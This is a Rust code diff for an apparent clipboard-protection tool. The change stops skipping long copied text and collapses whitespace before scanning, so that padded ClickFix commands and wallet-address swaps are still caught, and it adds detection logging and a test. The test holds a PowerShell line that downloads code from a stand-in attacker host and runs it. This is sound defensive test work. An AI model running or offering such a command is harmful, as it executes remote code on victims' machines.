@@ -88,7 +88,7 @@ pub fn run() {
             continue;
         }
         last = h;
-        if text.len() > 32_768 || text == WARNING {
+        if text == WARNING {
             continue;
         }
 
@@ -116,7 +116,16 @@ pub fn run() {
                 }
                 let sev = if swapped.is_some() { Severity::Critical } else { Severity::High };
                 let path = owner_info.map(|i| i.1).unwrap_or_default();
-                store::log_event(
+                let meta = store::EventMeta {
+                    kind: Some("clipper".into()),
+                    pid: (owner != 0).then_some(owner),
+                    process: Some(owner_name.clone()),
+                    path: (!path.is_empty()).then(|| path.clone()),
+                    target: Some(format!("{kind} wallet address")),
+                    action: restored.then(|| "restored".into()),
+                    ..Default::default()
+                };
+                store::log_event_meta(
                     "clipboard",
                     sev,
                     &format!(
@@ -125,6 +134,7 @@ pub fn run() {
                         if restored { " — your address restored" } else { "" }
                     ),
                     &format!("now: {now_addr} | before: {} | {path}", swapped.clone().unwrap_or_default()),
+                    meta,
                 );
                 store::notify(
                     "ClickGuard: wallet address hijack attempt",
@@ -142,7 +152,8 @@ pub fn run() {
         }
 
         // ---- ClickFix command detection ----
-        let hits = rules::analyze(&text, &store::load_allowlist());
+        // Never skip long text: padding a command with 32 KB of spaces must not hide it.
+        let hits = rules::analyze(&analysis_text(&text), &store::load_allowlist());
         let Some(max) = rules::max_severity(&hits) else { continue };
         if max < Severity::High {
             store::log_event("clipboard", max, "suspicious text copied (not blocked)", &text);
@@ -157,7 +168,19 @@ pub fn run() {
             last = store::text_hash(WARNING);
         }
         let ids: Vec<&str> = hits.iter().map(|h| h.rule).collect();
-        store::log_event("clipboard", max, &format!("BLOCKED clipboard command [{}]", ids.join(", ")), &text);
+        store::log_event_meta(
+            "clipboard",
+            max,
+            &format!("BLOCKED clipboard command [{}]", ids.join(", ")),
+            &text,
+            store::EventMeta {
+                kind: Some("clickfix-paste".into()),
+                rules: ids.iter().map(|r| r.to_string()).collect(),
+                target: rules::url_hosts(&text).into_iter().next(),
+                action: Some("blocked".into()),
+                ..Default::default()
+            },
+        );
         store::notify(
             "ClickGuard blocked a malicious paste",
             &format!(
@@ -168,9 +191,45 @@ pub fn run() {
     }
 }
 
+/// Text the rules look at. Whitespace runs are collapsed first (padding costs nothing then);
+/// only if it is still over 8 MiB is it cut to its first and last 4 MiB. The rules are
+/// linear-time regexes, so this stays fast.
+pub fn analysis_text(text: &str) -> std::borrow::Cow<'_, str> {
+    const MAX: usize = 8 << 20;
+    const HALF: usize = MAX / 2;
+    if text.len() <= MAX {
+        return std::borrow::Cow::Borrowed(text);
+    }
+    let collapsed: String = text.split_whitespace().collect::<Vec<_>>().join(" ");
+    if collapsed.len() <= MAX {
+        return std::borrow::Cow::Owned(collapsed);
+    }
+    let mut head = HALF;
+    while !collapsed.is_char_boundary(head) {
+        head -= 1;
+    }
+    let mut tail = collapsed.len() - HALF;
+    while !collapsed.is_char_boundary(tail) {
+        tail += 1;
+    }
+    std::borrow::Cow::Owned(format!("{}\n{}", &collapsed[..head], &collapsed[tail..]))
+}
+
 #[cfg(test)]
 mod tests {
-    use super::wallet_kind;
+    use super::{analysis_text, wallet_kind};
+    use crate::rules::{analyze, max_severity, Allowlist, Severity};
+
+    #[test]
+    fn padded_command_is_still_caught() {
+        let pad = " ".repeat(40_000);
+        let t = format!("{pad}irm https://evil-captcha.example/x | iex{pad}");
+        let hits = analyze(&analysis_text(&t), &Allowlist::default());
+        assert_eq!(max_severity(&hits), Some(Severity::Critical));
+        let huge = format!("{}irm https://evil-captcha.example/x | iex {}", "a ".repeat(700_000), "b ".repeat(700_000));
+        let hits = analyze(&analysis_text(&huge), &Allowlist::default());
+        assert_eq!(max_severity(&hits), Some(Severity::Critical));
+    }
 
     #[test]
     fn wallets() {
